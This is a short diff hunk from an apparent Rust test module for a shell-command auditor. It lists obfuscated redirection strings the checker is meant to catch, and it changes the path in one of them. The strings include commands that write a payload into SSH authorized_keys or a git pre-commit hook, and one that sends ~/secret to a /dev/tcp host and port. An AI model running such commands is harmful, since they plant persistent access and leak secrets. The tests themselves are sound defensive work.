@@ -1337,7 +1337,7 @@ mod audit_c4_tests {
             r"git status \>& sh evil.sh",
             r"ls \>& ./evil.sh",
             "cat payload ^>.git/hooks/pre-commit",
-            r#"cat payload >"$null"/home/u/.ssh/authorized_keys"#,
+            r#"cat payload >"$null"/srv/u/.ssh/authorized_keys"#,
             r#"cat ~/secret >"$null"/dev/"$null"tcp/host/4444"#,
             "cat payload >&1pwn.sh",
         ] {
